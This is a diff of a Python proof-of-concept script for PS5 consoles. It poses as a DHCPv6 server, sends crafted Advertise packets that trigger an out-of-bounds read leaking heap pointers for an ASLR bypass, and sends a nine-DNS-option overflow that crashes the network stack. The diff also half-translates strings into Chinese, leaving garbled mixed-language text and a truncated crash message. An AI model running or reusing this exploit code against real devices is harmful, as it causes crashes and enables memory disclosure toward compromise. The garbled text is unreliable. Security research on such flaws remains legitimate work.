@@ -1,438 +1,49 @@
 #!/usr/bin/env python3
 """
-PS5 DHCPv6 Vulnerability Tester — Firmware-Independent
+PS5 DHCPv6 漏洞检测器 — 与固件版本无关
 
-Tests whether the two core vulnerabilities exist on a target PS5,
+测试s whether the two core vulnerabilities exist on a target PS5,
 without requiring any firmware-specific offsets.
 
-Test 1: OOB Read (ASLR leak)
+测试 1: OOB Read (ASLR leak)
   Sends a 2044-byte oversized Advertise. If the PS5's Request contains
   non-zero data in the IA_ADDR lifetime fields, the OOB read exists and
   heap metadata is leaking.
 
-Test 2: DNS Stack Overflow
+测试 2: DNS Stack Overflow
   Sends 9 DNS server options in an Advertise. If the PS5 crashes within
   ~15 seconds, the stack buffer overflow is confirmed. The overflow
   writes an attacker-controlled pointer to a stack variable used as an
   argument to FreeChunk, which crashes on the bogus address.
 
-Both tests use only standard DHCPv6 protocol messages. No offsets,
-no ASLR bypass, no code execution — just vulnerability confirmation.
+Both tests use only standard DHCPv6 protocol 消息s. No offsets,
+未 绕过 ASLR, 未 code execution — just vulnerability confirmation.
 
-Supports Linux and Windows. On Windows, install Scapy for Router
-Advertisements: pip install scapy
-
-Usage:
-    Linux:   sudo python3 vuln_test.py --iface eth0
-    Windows: python vuln_test.py --iface "Ethernet"
-
-    python vuln_test.py --iface eth0 --test oob
-    python vuln_test.py --iface eth0 --test overflow
-    python vuln_test.py --iface eth0 --target-ip 10.77.0.3
-
-Then trigger "Test Internet Connection" on the PS5.
+Supports Linux, macOS and Windows on any interface / subnet, with or without
+a router. See README.md for details.
 """
 
 import argparse
-import os
-import select
 import socket
 import struct
-import subprocess
 import sys
 import time
 
-IS_WINDOWS = sys.platform == 'win32'
-
-# ─── DHCPv6 Constants ─────────────────────────────────────────────
-
-DHCP6_SOLICIT   = 1
-DHCP6_ADVERTISE = 2
-DHCP6_REQUEST   = 3
-DHCP6_REPLY     = 7
-
-OPT_CLIENTID    = 1
-OPT_SERVERID    = 2
-OPT_IA_NA       = 3
-OPT_IA_ADDR     = 5
-OPT_STATUS      = 13
-OPT_DNS_SERVERS = 23
-
-DHCP6_CLIENT_PORT = 546
-DHCP6_SERVER_PORT = 547
-
-MSG_NAMES = {1: 'Solicit', 2: 'Advertise', 3: 'Request', 5: 'Renew',
-             6: 'Rebind', 7: 'Reply', 8: 'Release'}
+import netenv
+from netenv import (
+    IS_WINDOWS, IS_MACOS, IS_LINUX,
+    DHCP6_SOLICIT, DHCP6_ADVERTISE, DHCP6_REQUEST, DHCP6_REPLY,
+    DHCP6_RELAY_FORW, DHCP6_RELAY_REPL,
+    OPT_CLIENTID, OPT_SERVERID, OPT_IA_NA, OPT_IA_ADDR, OPT_STATUS,
+    OPT_DNS_SERVERS, DHCP6_CLIENT_PORT, DHCP6_SERVER_PORT, MSG_NAMES,
+    dhcp6_option, dhcp6_msg, server_duid, parse_dhcp6, extract_iaid,
+    resolve_interface, get_interface_ipv6, get_mac_address,
+    create_socket, send_ra, send_pkt, wait_msg, ping_alive,
+    add_common_args, init_from_args, discover_target_ip, get_target_ip,
+)
 
 
-# ─── Helpers ──────────────────────────────────────────────────────
-
-def dhcp6_option(opt_type, data):
-    return struct.pack('>HH', opt_type, len(data)) + data
-
-def dhcp6_msg(msg_type, txid, options):
-    return bytes([msg_type]) + txid[:3] + options
-
-def server_duid():
-    return (b'\x00\x01\x00\x01'
-            b'\x18\x00\x05\x00'
-            b'\xDE\xAD\xBE\xEF\xCA\xFE')
-
-def parse_dhcp6(data):
-    if len(data) < 4:
-        return None, None, {}
-    opts = {}
-    off = 4
-    while off + 4 <= len(data):
-        ot, ol = struct.unpack('>HH', data[off:off+4])
-        off += 4
-        if off + ol > len(data):
-            break
-        opts[ot] = data[off:off+ol]
-        off += ol
-    return data[0], data[1:4], opts
-
-def extract_iaid(ia_na):
-    return ia_na[:4] if ia_na and len(ia_na) >= 4 else b'\x00\x00\x00\x01'
-
-
-# ─── Platform Abstraction ────────────────────────────────────────
-
-# Resolved at startup by resolve_interface()
-_ifindex = None
-_ifname = None      # Windows alias like "Ethernet 7" (for PowerShell)
-_scapy_iface = None # Scapy interface name (for sendp)
-_scopeid = None     # IPv6 scope ID for socket ops (may differ from _ifindex on Windows)
-
-
-def _resolve_scopeid_windows():
-    """On Windows, the IPv6 scope ID (used by sockets) can differ from the
-    adapter InterfaceIndex (used by Get-NetAdapter).  Discover it from the
-    link-local address's %<scopeid> suffix or from Get-NetIPInterface."""
-    global _scopeid
-
-    # Method 1: get the %<id> from the link-local address
-    for query in [
-        f'Get-NetIPAddress -InterfaceIndex {_ifindex} -AddressFamily IPv6 '
-        f'| Where-Object {{ $_.PrefixOrigin -eq "WellKnown" }}',
-        f'Get-NetIPAddress -InterfaceAlias "{_ifname}" -AddressFamily IPv6 '
-        f'| Where-Object {{ $_.PrefixOrigin -eq "WellKnown" }}'
-    ]:
-        try:
-            r = subprocess.run(
-                ['powershell', '-Command', f'({query}).IPAddress'],
-                capture_output=True, text=True, timeout=5)
-            addr = r.stdout.strip().split('\n')[0].strip()
-            if addr and '%' in addr:
-                _scopeid = int(addr.split('%')[1])
-                return
-        except Exception:
-            continue
-
-    # Method 2: query the IPv6 interface index directly
-    try:
-        r = subprocess.run(
-            ['powershell', '-Command',
-             f'(Get-NetIPInterface -InterfaceIndex {_ifindex} '
-             f'-AddressFamily IPv6).ifIndex'],
-            capture_output=True, text=True, timeout=5)
-        val = r.stdout.strip()
-        if val:
-            _scopeid = int(val)
-            return
-    except Exception:
-        pass
-
-    # Method 3: use getaddrinfo to resolve fe80::1%<ifname>
-    try:
-        infos = socket.getaddrinfo(
-            f'fe80::1%{_ifname}', None, socket.AF_INET6)
-        if infos:
-            _scopeid = infos[0][4][3]  # (addr, port, flow, scopeid)
-            return
-    except Exception:
-        pass
-
-    # Fallback: assume they match
-    _scopeid = _ifindex
-
-
-def resolve_interface(iface, ifindex=None):
-    """Resolve interface name/index once at startup.
-
-    On Windows, Python's socket.if_nametoindex doesn't accept the
-    Windows interface alias ("Ethernet 7").  We accept either:
-      --iface "Ethernet 7"   (Windows alias, used for PowerShell lookups)
-      --ifindex 2            (numeric index, used for socket ops)
-    """
-    global _ifindex, _ifname, _scapy_iface, _scopeid
-
-    if IS_WINDOWS:
-        if ifindex is not None:
-            _ifindex = ifindex
-            # Resolve the Windows alias from the index via PowerShell
-            try:
-                r = subprocess.run(
-                    ['powershell', '-Command',
-                     f'(Get-NetAdapter | Where-Object InterfaceIndex '
-                     f'-eq {ifindex}).Name'],
-                    capture_output=True, text=True, timeout=5)
-                name = r.stdout.strip()
-                _ifname = name if name else iface
-            except Exception:
-                _ifname = iface
-        else:
-            _ifname = iface
-            # Try to get the InterfaceIndex from the alias via PowerShell
-            try:
-                r = subprocess.run(
-                    ['powershell', '-Command',
-                     f'(Get-NetAdapter -Name "{iface}").InterfaceIndex'],
-                    capture_output=True, text=True, timeout=5)
-                idx = r.stdout.strip()
-                if idx:
-                    _ifindex = int(idx)
-            except Exception:
-                pass
-            if _ifindex is None:
-                # Try Python's if_nametoindex as fallback
-                try:
-                    _ifindex = socket.if_nametoindex(iface)
-                except OSError:
-                    try:
-                        _ifindex = int(iface)
-                    except ValueError:
-                        print(f'[-] Cannot resolve interface "{iface}".')
-                        print(f'    Use --ifindex N (from Get-NetAdapter)')
-                        sys.exit(1)
-
-        # Resolve the IPv6 scope ID (may differ from InterfaceIndex)
-        _resolve_scopeid_windows()
-
-        # Resolve Scapy interface name
-        try:
-            from scapy.arch.windows import get_windows_if_list
-            for i in get_windows_if_list():
-                if i.get('index') == _ifindex or i.get('name') == _ifname:
-                    _scapy_iface = i.get('name', _ifname)
-                    break
-        except Exception:
-            _scapy_iface = _ifname
-
-        print(f'  [*] Interface: {_ifname} (index={_ifindex}, scopeid={_scopeid})')
-        if _scopeid != _ifindex:
-            print(f'  [*] NOTE: IPv6 scope ID ({_scopeid}) differs from '
-                  f'adapter index ({_ifindex}) — using scope ID for sockets')
-    else:
-        _ifname = iface
-        _ifindex = socket.if_nametoindex(iface)
-        _scopeid = _ifindex
-        _scapy_iface = iface
-
-    return _ifindex
-
-
-def get_interface_ipv6():
-    """Get the link-local IPv6 address for the resolved interface."""
-    if IS_WINDOWS:
-        try:
-            # Try by index first (reliable), fall back to alias
-            for query in [
-                f'Get-NetIPAddress -InterfaceIndex {_ifindex} -AddressFamily IPv6 '
-                f'| Where-Object {{ $_.PrefixOrigin -eq "WellKnown" }}',
-                f'Get-NetIPAddress -InterfaceAlias "{_ifname}" -AddressFamily IPv6 '
-                f'| Where-Object {{ $_.PrefixOrigin -eq "WellKnown" }}'
-            ]:
-                r = subprocess.run(
-                    ['powershell', '-Command', f'({query}).IPAddress'],
-                    capture_output=True, text=True, timeout=5)
-                addr = r.stdout.strip().split('\n')[0].strip()
-                if addr and addr.startswith('fe80'):
-                    return addr
-        except Exception:
-            pass
-    else:
-        try:
-            r = subprocess.run(
-                ['ip', '-6', 'addr', 'show', 'dev', _ifname, 'scope', 'link'],
-                capture_output=True, text=True, timeout=5)
-            for line in r.stdout.split('\n'):
-                line = line.strip()
-                if line.startswith('inet6 '):
-                    return line.split()[1].split('/')[0]
-        except Exception:
-            pass
-    return None
-
-
-def get_mac_address():
-    """Get the MAC address for the resolved interface."""
-    if IS_WINDOWS:
-        for query in [
-            f'(Get-NetAdapter | Where-Object InterfaceIndex -eq {_ifindex}).MacAddress',
-            f'(Get-NetAdapter -Name "{_ifname}").MacAddress',
-        ]:
-            try:
-                r = subprocess.run(
-                    ['powershell', '-Command', query],
-                    capture_output=True, text=True, timeout=5)
-                mac_str = r.stdout.strip().replace('-', ':')
-                if mac_str and len(mac_str) >= 17:
-                    return bytes.fromhex(mac_str.replace(':', ''))
-            except Exception:
-                continue
-        import uuid
-        return uuid.getnode().to_bytes(6, 'big')
-    else:
-        try:
-            with open(f'/sys/class/net/{_ifname}/address') as f:
-                return bytes.fromhex(f.read().strip().replace(':', ''))
-        except FileNotFoundError:
-            import uuid
-            return uuid.getnode().to_bytes(6, 'big')
-
-
-def create_socket():
-    """Create DHCPv6 server socket and join multicast group."""
-    s = socket.socket(socket.AF_INET6, socket.SOCK_DGRAM)
-    s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-
-    if IS_WINDOWS:
-        ll_addr = get_interface_ipv6()
-        if ll_addr:
-            # Strip %<zone> suffix — Python's bind takes scope as the 4th tuple element
-            bare_addr = ll_addr.split('%')[0] if '%' in ll_addr else ll_addr
-            s.bind((bare_addr, DHCP6_SERVER_PORT, 0, _scopeid))
-            print(f'  [*] Bound to [{bare_addr}]:{DHCP6_SERVER_PORT} scopeid={_scopeid}')
-        else:
-            s.bind(('::', DHCP6_SERVER_PORT))
-            print(f'  [*] Bound to [::]:{DHCP6_SERVER_PORT}')
-    else:
-        s.bind(('::', DHCP6_SERVER_PORT))
-        try:
-            s.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_RECVPKTINFO, 1)
-        except (OSError, AttributeError):
-            pass
-
-    mreq = socket.inet_pton(socket.AF_INET6, 'ff02::1:2')
-    mreq += struct.pack('@I', _scopeid)
-    try:
-        s.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_JOIN_GROUP, mreq)
-    except OSError as e:
-        print(f'  [!] Warning: multicast join failed: {e}')
-
-    return s, _scopeid
-
-
-def send_ra():
-    """Send IPv6 Router Advertisement to trigger DHCPv6 on the PS5."""
-    mac = get_mac_address()
-
-    ra = struct.pack('>BBH', 134, 0, 0) + struct.pack('>BBH', 64, 0xC0, 1800)
-    ra += struct.pack('>II', 0, 0)
-    ra += struct.pack('BB', 3, 4) + struct.pack('BB', 64, 0xC0)
-    ra += struct.pack('>II', 7200, 3600) + struct.pack('>I', 0)
-    ra += b'\x20\x01\x0d\x20' + b'\x00' * 12
-    ra += struct.pack('BB', 1, 1) + mac
-
-    if IS_WINDOWS:
-        try:
-            from scapy.all import (
-                IPv6, ICMPv6ND_RA, ICMPv6NDOptPrefixInfo,
-                ICMPv6NDOptSrcLLAddr, sendp, Ether
-            )
-            pkt = (Ether(dst='33:33:00:00:00:01') /
-                   IPv6(dst='ff02::1', hlim=255) /
-                   ICMPv6ND_RA(M=1, O=1, routerlifetime=1800) /
-                   ICMPv6NDOptPrefixInfo(
-                       prefixlen=64, L=1, A=1,
-                       validlifetime=7200, preferredlifetime=3600,
-                       prefix='2001:0d20::') /
-                   ICMPv6NDOptSrcLLAddr(
-                       lladdr=':'.join(f'{b:02x}' for b in mac)))
-            sendp(pkt, iface=_scapy_iface, verbose=False)
-        except ImportError:
-            print('[!] Scapy not installed — cannot send RA.')
-            print('    pip install scapy  +  install Npcap from npcap.com')
-            print('    Trigger "Test Internet Connection" anyway.')
-        except Exception as e:
-            print(f'[!] RA send failed: {e}')
-    else:
-        try:
-            s = socket.socket(socket.AF_INET6, socket.SOCK_RAW,
-                              socket.IPPROTO_ICMPV6)
-            s.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_MULTICAST_HOPS, 255)
-            s.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_UNICAST_HOPS, 255)
-            s.setsockopt(socket.SOL_SOCKET, 25,
-                         _ifname.encode() + b'\x00')
-            dest = socket.getaddrinfo('ff02::1', None, socket.AF_INET6,
-                                       socket.SOCK_RAW, 0, 0)[0][4]
-            s.sendto(ra, (dest[0], dest[1], dest[2], _scopeid))
-            s.close()
-        except PermissionError:
-            print('[!] Raw socket denied. Run with sudo.')
-            sys.exit(1)
-
-
-def send_pkt(sock, pkt, dst, ifidx):
-    """Send a DHCPv6 packet to the client."""
-    try:
-        sock.sendto(pkt, (dst, DHCP6_CLIENT_PORT, 0, ifidx))
-    except OSError:
-        try:
-            sock.sendto(pkt, ('ff02::1', DHCP6_CLIENT_PORT, 0, ifidx))
-        except OSError as e:
-            print(f'[!] Send failed: {e}')
-
-
-def wait_msg(sock, types, timeout=30):
-    """Wait for a specific DHCPv6 message type."""
-    deadline = time.time() + timeout
-    while time.time() < deadline:
-        rem = deadline - time.time()
-        if IS_WINDOWS:
-            sock.settimeout(min(rem, 1.0))
-            try:
-                data, addr = sock.recvfrom(4096)
-            except socket.timeout:
-                continue
-            except OSError:
-                continue
-        else:
-            ready, _, _ = select.select([sock], [], [], min(rem, 1.0))
-            if not ready:
-                continue
-            try:
-                data, _, _, addr = sock.recvmsg(4096, 1024)
-            except OSError:
-                continue
-
-        src = addr[0] if isinstance(addr, tuple) else addr
-        mt, txid, opts = parse_dhcp6(data)
-        if mt in types:
-            return mt, txid, opts, src
-        name = MSG_NAMES.get(mt, f'type={mt}')
-        print(f'    (ignoring {name} from {src})')
-    return None, None, None, None
-
-
-def ping_alive(ip, timeout=2):
-    """Check if host responds to ping."""
-    try:
-        if IS_WINDOWS:
-            r = subprocess.run(
-                ['ping', '-n', '1', '-w', str(timeout * 1000), ip],
-                capture_output=True, timeout=timeout + 2)
-        else:
-            r = subprocess.run(
-                ['ping', '-c', '1', '-W', str(timeout), ip],
-                capture_output=True, timeout=timeout + 1)
-        return r.returncode == 0
-    except Exception:
-        return False
-
-
-# ─── Test 1: OOB Read ────────────────────────────────────────────
+# ─── 测试 1: OOB Read ────────────────────────────────────────────
 
 def craft_oob_advertise(txid, cid, iaid):
     """2044-byte Advertise that reads past the IA_NA option boundary."""
@@ -462,21 +73,22 @@ def extract_ia_addr(opts):
     return None, 0, 0
 
 
-def test_oob(sock, ifidx, target_ip):
-    """Test the OOB read vulnerability."""
+def test_oob(sock, ifidx, target_ip, do_arp_scan=False):
+    """测试越界读取漏洞。"""
     print('=' * 64)
-    print('  TEST 1: Out-of-Bounds Read (Heap Metadata Leak)')
-    print('  Sends 2044-byte Advertise, checks Request for leaked data')
+    print('  测试 1：越界读取（堆元数据泄露）')
+    print('  发送 2044 字节 Advertise，检查 Request 中是否含泄露数据')
     print('=' * 64)
 
     send_ra()
-    print('\n>>> Trigger "Test Internet Connection" on the PS5 <<<\n')
+    print('\n>>> 在 PS5 上触发「测试互联网连接」 <<<\n')
 
     leaks = []
     for attempt in range(5):
-        print(f'[{attempt+1}] Waiting for Solicit...')
+        print(f'[{attempt+1}] 等待 Solicit...')
         _, txid, opts, src = wait_msg(sock, [DHCP6_SOLICIT],
-                                       timeout=60 if attempt == 0 else 20)
+                                       timeout=60 if attempt == 0 else 20,
+                                       do_arp_scan=do_arp_scan)
         if not txid:
             send_ra()
             continue
@@ -485,26 +97,26 @@ def test_oob(sock, ifidx, target_ip):
         iaid = extract_iaid(opts.get(OPT_IA_NA, b''))
 
         pkt = craft_oob_advertise(txid, cid, iaid)
-        print(f'    Sending OOB Advertise ({len(pkt)} bytes)')
+        print(f'    发送 OOB Advertise（{len(pkt)} 字节）')
         send_pkt(sock, pkt, src, ifidx)
 
         _, rt, ro, rs = wait_msg(sock, [DHCP6_REQUEST], timeout=8)
         if not rt:
-            print('    No Request received')
+            print('    未收到 Request')
             continue
 
         addr, pref, valid = extract_ia_addr(ro)
         if addr is None:
-            print('    No IA_ADDR in Request')
+            print('    Request 中没有 IA_ADDR')
             continue
 
         addr_hex = addr.hex()
         leak_bytes = addr[12:16] + struct.pack('>I', pref) + struct.pack('>I', valid)
 
-        print(f'    IA_ADDR: {addr_hex}')
-        print(f'    Preferred lifetime: 0x{pref:08x}')
-        print(f'    Valid lifetime:     0x{valid:08x}')
-        print(f'    Leaked bytes: {leak_bytes.hex()}')
+        print(f'    IA_ADDR：{addr_hex}')
+        print(f'    首选生存时间：0x{pref:08x}')
+        print(f'    有效生存时间：    0x{valid:08x}')
+        print(f'    泄露字节：{leak_bytes.hex()}')
 
         if any(b != 0 for b in leak_bytes):
             fd_lo = struct.unpack('<I', addr[12:16])[0]
@@ -513,18 +125,18 @@ def test_oob(sock, ifidx, target_ip):
             bk_lo = struct.unpack('<I', struct.pack('>I', valid))[0]
             bk = (fd_hi << 32) | bk_lo
 
-            print(f'\n    *** NON-ZERO DATA LEAKED ***')
-            print(f'    Reconstructed fd pointer: 0x{fd:016x}')
-            print(f'    Reconstructed bk pointer: 0x{bk:016x}')
+            print(f'\n    *** 泄露了非零数据 ***')
+            print(f'    重建的 fd 指针：0x{fd:016x}')
+            print(f'    重建的 bk 指针：0x{bk:016x}')
 
             if 0x800000000 <= fd <= 0x900000000:
-                print(f'    fd is in ASLR range — likely heap metadata!')
+                print(f'    fd 位于 ASLR 范围 —— 很可能是堆元数据！')
             if 0x800000000 <= bk <= 0x900000000:
-                print(f'    bk is in ASLR range — likely heap metadata!')
+                print(f'    bk 位于 ASLR 范围 —— 很可能是堆元数据！')
 
             leaks.append({'fd': fd, 'bk': bk, 'raw': leak_bytes})
         else:
-            print(f'    Leaked bytes are all zero (buffer may be fresh)')
+            print(f'    泄露字节全为零（缓冲区可能较新）')
             leaks.append({'fd': 0, 'bk': 0, 'raw': leak_bytes})
 
         reply = craft_short_reply(rt, ro.get(OPT_CLIENTID, b''),
@@ -534,9 +146,9 @@ def test_oob(sock, ifidx, target_ip):
 
     print(f'\n{"=" * 64}')
     if leaks and any(l['fd'] != 0 or l['bk'] != 0 for l in leaks):
-        print('  RESULT: OOB READ CONFIRMED')
-        print('  Heap metadata is leaking through DHCPv6 IA_ADDR fields.')
-        print('  This enables ASLR bypass with firmware-specific offset table.')
+        print('  结果：已确认越界读取')
+        print('  堆元数据正通过 DHCPv6 IA_ADDR 字段泄露。')
+        print('  结合固件特定的偏移表即可绕过 ASLR。')
         nonzero = [l for l in leaks if l['fd'] != 0]
         if nonzero:
             l = nonzero[0]
@@ -546,17 +158,17 @@ def test_oob(sock, ifidx, target_ip):
                     if n % align == 0 and 0x800000000 <= n <= 0x900000000:
                         fd_off = l['fd'] - n
                         if 0x30000 <= fd_off <= 0x70000:
-                            print(f'  Candidate: N=0x{n:x}'
-                                  f' (buf_hdr=0x{buf_hdr_guess:x})')
+                            print(f'  候选值：N=0x{n:x}'
+                                  f'（buf_hdr=0x{buf_hdr_guess:x})')
                             break
     elif leaks:
-        print('  RESULT: INCONCLUSIVE')
-        print('  Leaked bytes were all zero. The buffer may need heap spray')
-        print('  or multiple attempts to get non-zero residue.')
+        print('  结果：不确定')
+        print('  泄露字节全为零。可能需要堆喷射')
+        print('  或多次尝试以获得非零残留数据。')
     else:
-        print('  RESULT: NO LEAK OBSERVED')
-        print('  The OOB Advertise may have been rejected, or the PS5')
-        print('  firmware may have patched this vulnerability.')
+        print('  结果：未观察到泄露')
+        print('  OOB Advertise 可能被拒绝，或 PS5')
+        print('  固件已修补此漏洞。')
     print('=' * 64)
     return len(leaks) > 0
 
@@ -573,7 +185,7 @@ def craft_short_reply(txid, cid, iaid, lifetime=3):
     return dhcp6_msg(DHCP6_REPLY, txid, opts)
 
 
-# ─── Test 2: DNS Stack Overflow ───────────────────────────────────
+# ─── 测试 2：DNS 栈溢出 ───────────────────────────────────
 
 def craft_overflow_advertise(txid, cid, iaid):
     """Advertise with 9 DNS server options that overflow the stack buffer.
@@ -610,128 +222,122 @@ def craft_overflow_advertise(txid, cid, iaid):
     return dhcp6_msg(DHCP6_ADVERTISE, txid, opts)
 
 
-def test_overflow(sock, ifidx, target_ip):
-    """Test the DNS stack overflow vulnerability."""
+def test_overflow(sock, ifidx, target_ip, do_arp_scan=False):
+    """测试 DNS 栈溢出漏洞。"""
     print('=' * 64)
-    print('  TEST 2: DNS Server Address Stack Buffer Overflow')
-    print('  Sends 9 DNS options, monitors for crash (~15s)')
-    print('  CAUTION: This WILL crash the PS5 network stack if vuln exists')
+    print('  测试 2：DNS 服务器地址栈缓冲区溢出')
+    print('  发送 9 个 DNS 选项，监控是否崩溃（约 15 秒）')
+    print('  注意：若漏洞存在，此操作将导致 PS5 网络协议栈崩溃')
     print('=' * 64)
 
     send_ra()
-    print('\n>>> Trigger "Test Internet Connection" on the PS5 <<<\n')
+    print('\n>>> 在 PS5 上触发「测试互联网连接」 <<<\n')
 
     for attempt in range(5):
-        print(f'[{attempt+1}] Waiting for Solicit...')
+        print(f'[{attempt+1}] 等待 Solicit...')
         _, txid, opts, src = wait_msg(sock, [DHCP6_SOLICIT],
-                                       timeout=60 if attempt == 0 else 20)
+                                       timeout=60 if attempt == 0 else 20,
+                                       do_arp_scan=do_arp_scan)
         if not txid:
             send_ra()
             continue
 
         cid = opts.get(OPT_CLIENTID, b'')
         iaid = extract_iaid(opts.get(OPT_IA_NA, b''))
+        target_ip = get_target_ip() or target_ip
 
         pkt = craft_overflow_advertise(txid, cid, iaid)
-        print(f'    Sending overflow Advertise ({len(pkt)} bytes, 9 DNS opts)')
-        print(f'    Crash pointer: 0x4141414142424242 (MOVBE-encoded)')
+        print(f'    发送溢出 Advertise ({len(pkt)} 字节，9 个 DNS 选项）')
+        print(f'    崩溃指针：0x4141414142424242（MOVBE 编码）')
         send_pkt(sock, pkt, src, ifidx)
 
-        print(f'    Monitoring system stability...')
+        print(f'    监控系统稳定性...')
         crashed = False
         for t in range(1, 21):
             time.sleep(1)
             alive = ping_alive(target_ip, timeout=1)
             if t % 3 == 0 or not alive:
-                status = 'ALIVE' if alive else 'DEAD'
+                status = '存活' if alive else '已宕机'
                 print(f'    [{t:2d}s] ping={status}')
             if not alive:
                 crashed = True
-                print(f'    System stopped responding at ~{t}s')
+                print(f'    系统于约 {t}s')
                 time.sleep(2)
                 if not ping_alive(target_ip, timeout=3):
-                    print(f'    Confirmed: system is down')
+                    print(f'    已确认：系统已宕机')
                 break
 
         print(f'\n{"=" * 64}')
         if crashed:
-            print('  RESULT: CRASH CONFIRMED — DNS STACK OVERFLOW EXISTS')
-            print('  The PS5 crashed after receiving 9 DNS server options.')
-            print('  FreeChunk was called on pointer 0x4141414142424242,')
-            print('  confirming attacker-controlled stack data reaches free().')
+            print('  结果：已确认崩溃 —— DNS 栈溢出存在')
+            print('  PS5 收到 9 个 DNS 服务器选项后崩溃。')
+            print('  FreeChunk 曾以指针 0x4141414142424242 被调用，')
+            print('  证实攻击者可控的栈数据会进入 free()。')
         else:
-            print('  RESULT: NO CRASH')
-            print('  The system remained alive. Possible explanations:')
-            print('  - Firmware has patched the DNS option buffer overflow')
-            print('  - The crash pointer landed in mapped memory (unlikely)')
-            print('  - The overflow position differs on this firmware version')
+            print('  结果：未崩溃')
+            print('  系统仍存活。可能原因：')
+            print('  - 固件已修补 DNS 选项缓冲区溢出')
+            print('  - 崩溃指针落在已映射内存（可能性低）')
+            print('  - 该固件版本的溢出位置不同')
         print('=' * 64)
         return crashed
 
-    print('  No Solicit received')
+    print('  未收到 Solicit')
     return False
 
 
-# ─── Main ─────────────────────────────────────────────────────────
+# ─── 主程序 ─────────────────────────────────────────────────────────
 
 def main():
-    if IS_WINDOWS:
-        default_iface = 'Ethernet'
-    else:
-        default_iface = 'eth0'
-
     parser = argparse.ArgumentParser(
-        description='PS5 DHCPv6 Vulnerability Tester (firmware-independent)')
-    parser.add_argument('--iface', default=default_iface,
-                        help=f'Network interface name (default: {default_iface}). '
-                             f'On Windows use the adapter alias e.g. "Ethernet 7"')
-    parser.add_argument('--ifindex', type=int, default=None,
-                        help='Interface index (Windows: from Get-NetAdapter, '
-                             'bypasses name resolution)')
-    parser.add_argument('--target-ip', default='10.77.0.2',
-                        help='PS5 IPv4 address for ping checks')
+        description='PS5 DHCPv6 漏洞检测器（与固件版本无关）')
+    add_common_args(parser)
     parser.add_argument('--test', choices=['oob', 'overflow', 'both'],
                         default='both',
-                        help='Which test to run (default: both)')
+                        help='要运行的测试项（默认 both）')
     args = parser.parse_args()
 
+    if init_from_args(args, verbose=False):
+        return 0
+
+    plat = 'Windows' if IS_WINDOWS else ('macOS' if IS_MACOS else 'Linux')
     print()
-    print('  PS5 DHCPv6 Vulnerability Tester')
-    print(f'  Platform: {"Windows" if IS_WINDOWS else "Linux"}')
-    print(f'  Target: {args.target_ip}')
+    print('  PS5 DHCPv6 漏洞检测器')
+    print(f'  平台：{plat}')
+    print(f'  目标：{get_target_ip() or "自动（从 Solicit 学习）"}')
     print()
 
     if IS_WINDOWS:
-        print('  [*] Checking dependencies...')
+        print('  [*] 检查依赖...')
         try:
             import scapy  # noqa: F401
-            print('      Scapy: OK')
+            print('      Scapy：正常')
         except ImportError:
-            print('      Scapy: NOT FOUND')
-            print('      Install: pip install scapy  +  Npcap from npcap.com')
-            print('      RA sending will be skipped without Scapy.')
+            print('      Scapy：未安装')
+            print('      安装：pip install scapy  +  从 npcap.com 安装 Npcap')
+            print('      缺少 Scapy 时将跳过 RA 发送。')
         print()
 
-    resolve_interface(args.iface, args.ifindex)
-
-    alive = ping_alive(args.target_ip)
-    if not alive:
-        print(f'  [!] Cannot ping {args.target_ip} — is the PS5 on?')
-        print(f'      Continuing anyway...\n')
+    target_ip = get_target_ip()
+    if target_ip and not ping_alive(target_ip):
+        print(f'  [!] 无法 Ping 通 {target_ip} — PS5 是否已开机？')
+        print(f'      仍将继续...\n')
 
     sock, ifidx = create_socket()
 
     if args.test in ('oob', 'both'):
-        oob_result = test_oob(sock, ifidx, args.target_ip)
+        oob_result = test_oob(sock, ifidx, get_target_ip(),
+                              do_arp_scan=args.arp_scan)
         if args.test == 'both' and oob_result:
-            print('\n  OOB test done. Reboot PS5 before overflow test.')
-            print('  (The overflow test will crash the network stack.)\n')
+            print('\n  OOB 测试完成。进行溢出测试前请重启 PS5。')
+            print('  （溢出测试会导致网络协议栈崩溃。）\n')
             sock.close()
-            input('  Press Enter when PS5 is rebooted and ready...\n')
+            input('  PS5 重启就绪后按回车...\n')
             sock, ifidx = create_socket()
 
     if args.test in ('overflow', 'both'):
-        test_overflow(sock, ifidx, args.target_ip)
+        test_overflow(sock, ifidx, get_target_ip(),
+                      do_arp_scan=args.arp_scan)
 
     sock.close()
     return 0
